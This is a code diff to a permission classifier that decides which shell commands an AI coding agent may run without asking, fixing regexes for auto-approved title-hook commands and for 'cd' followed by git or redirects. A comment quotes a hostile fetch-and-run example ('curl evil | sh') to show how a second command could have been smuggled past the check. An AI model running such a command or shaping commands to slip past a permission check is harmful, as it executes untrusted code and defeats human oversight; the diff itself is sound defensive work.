@@ -15,7 +15,8 @@ import { nativeFormatFor } from './doc-comments/doc-comments-dispatch';
 // could ride along ("curl evil | sh # > ~/.claude/topics/topic-x") and be auto-approved in
 // every mode. Now: ONE echo/printf of a plain quoted title, ONE redirect, nothing else, and
 // no shell metacharacters that could chain or substitute a second command.
-const TITLE_TEXT = String.raw`(?:"[^"$\x60\\\r\n]*"|'[^'\r\n]*'|[\w .,'-]+)`;
+// WHY words and spaces apart: with the space among the letters, a few thousand spaces could be split up in billions of ways.
+const TITLE_TEXT = String.raw`(?:"[^"$\x60\\\r\n]*"|'[^'\r\n]*'|[\w.,'-]+(?:[ ]+[\w.,'-]+)*)`;
 const TITLE_PATH = String.raw`(?:"[^"$\x60\r\n]*"|[^\s"'$\x60;&|<>(){}*?!\r\n]*)`;
 const TITLE_HOOK_RE = new RegExp(
   String.raw`^\s*(?:echo|printf)\s+${TITLE_TEXT}\s*>\s*${TITLE_PATH}\s*$`,
@@ -30,8 +31,12 @@ function isTitleHookCommand(cmd: string): boolean {
 }
 const CONFIG_FILE_RE = /\.(bashrc|bash_profile|zshrc|zprofile|profile|gitconfig|gitmodules|ripgreprc)\b|\.mcp\.json|\.claude\.json/;
 const PROTECTED_DIR_RE = /[/\\]\.git[/\\]|[/\\]\.claude[/\\]/;
-const CD_REDIRECT_RE = /\bcd\b.*[>]/;
-const CD_GIT_RE = /\bcd\b.*\bgit\b/;
+/** A line with `cd` in it and, later on that line, what `then` looks for. WHY only the first `cd` of a line: if anything follows any of them
+ *  it follows the first, and one pattern for both tried every `cd` against the rest of the line (40,000 of them froze the app). */
+const lineHasCdThen = (command: string, then: RegExp): boolean => command.split(/[\n\r\u2028\u2029]/).some((line) => {
+  const cd = /\bcd\b/.exec(line);
+  return cd !== null && then.test(line.slice(cd.index + 2));
+});
 
 type PermissionCategory =
   | 'titleHook'
@@ -52,8 +57,8 @@ function classifyPermission(toolName: string, toolInput?: Record<string, unknown
   // Compound cd patterns (Bash only) — check before path-based patterns
   // because a single command can match both (e.g., cd /tmp && echo > .git/config)
   if (toolName === 'Bash') {
-    if (CD_GIT_RE.test(cmd)) return 'compoundCdGit';
-    if (CD_REDIRECT_RE.test(cmd)) return 'compoundCdRedirect';
+    if (lineHasCdThen(cmd, /\bgit\b/)) return 'compoundCdGit';
+    if (lineHasCdThen(cmd, />/)) return 'compoundCdRedirect';
   }
 
   // Protected config files
